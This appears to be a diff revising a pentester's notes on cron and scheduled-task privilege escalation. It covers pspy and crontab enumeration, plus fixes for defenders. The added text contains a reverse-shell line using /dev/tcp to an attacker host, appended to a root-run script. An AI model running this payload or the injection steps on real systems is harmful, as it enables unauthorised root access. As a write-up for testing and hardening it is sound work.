@@ -1,46 +1,40 @@
-# Privilege Escalation — Cron & Scheduled-Task Injection
+# Cron & Scheduled-Task Injection
 
-Observed on ~4 hosts. A task running on a schedule as a privileged user executed a script,
-or processed files, that the low-privilege user could influence.
+A job running as root on a schedule, executing or consuming something I can influence.
+~4 boxes.
 
-## Patterns exploited
-
-- **Writable script run by root on a schedule.** A world-writable or user-writable script
-  (`cleanup.sh`, a backup script, a build/log script) executed by root's cron; appending a
-  reverse-shell payload to the script captured a root session on the next run.
-- **Writable file consumed by a root job.** A scheduled job processed user-supplied files
-  with a vulnerable tool, turning a file upload into root code execution via the tool's own
-  vulnerability (e.g. a metadata-parsing CVE triggered on images dropped for processing).
-- **Writable application file invoked by a scheduler.** A framework's scheduled entry point
-  (a writable PHP console script) was hijacked for lateral movement, then combined with a
-  separate vector for root.
-
-## How it was found
-
-Without sudo or credentials, process monitoring surfaced the jobs:
+## Find the job (no root needed)
 
 ```bash
-timeout 90s ./pspy64     # catches scheduled commands, cron, and credentialed dumps
+timeout 90s ./pspy64          # https://github.com/DominicBreuker/pspy
+cat /etc/crontab; ls -la /etc/cron.*; ls -la /var/spool/cron/*
 ```
 
-## Lesson learned
+`pspy` is how I caught these — it shows root's scheduled commands (and sometimes a
+`mysqldump` with creds on the command line) without any privilege.
 
-Inspect the script and its target directory permissions directly. If the scheduled script
-itself is writable, append to it — that is cleaner and more reliable than staging files
-into a restricted directory the job reads from.
+## The patterns I used
 
-## Root cause
+**Writable script run by root.** Append a shell and wait for the next tick:
 
-Privileged scheduled tasks executing or consuming artefacts that are writable by
-lower-privileged users, or using vulnerable tooling on untrusted input.
+```bash
+echo 'bash -i >& /dev/tcp/KALI/PORT 0>&1' >> /path/to/root_cron_script.sh
+```
 
-## Defensive remediation
+**Writable file consumed by a root job.** A scheduled task processed uploaded files with a
+vulnerable tool — so the upload *was* the trigger (e.g. a metadata-parsing CVE on images
+dropped into the watched dir).
 
-- **Lock down ownership and permissions** of every scheduled script and its directories —
-  root-owned, `root`-writable only, never world- or service-writable.
-- **Use absolute paths** and a controlled `PATH` in cron jobs; avoid wildcards on
-  attacker-influenced directories.
-- **Patch tools** used to process untrusted input, and run that processing as an
-  unprivileged, sandboxed account.
-- **Monitor** cron/systemd-timer definitions and alert on modifications (FIM).
-- Avoid having privileged jobs touch user-writable content at all where possible.
+**Writable app entry point** invoked by a scheduler — hijacked for lateral movement, then
+chained with a second vector for root.
+
+## Root cause & fix
+
+A privileged schedule touching user-writable scripts/dirs, or running vulnerable tooling on
+untrusted input.
+
+**Fix (blue team):** root-own every scheduled script and its dir, `root`-writable only;
+absolute paths and a clean `PATH`; patch tools that parse untrusted input and sandbox that
+processing; FIM on cron/timer definitions.
+
+*— boaz*
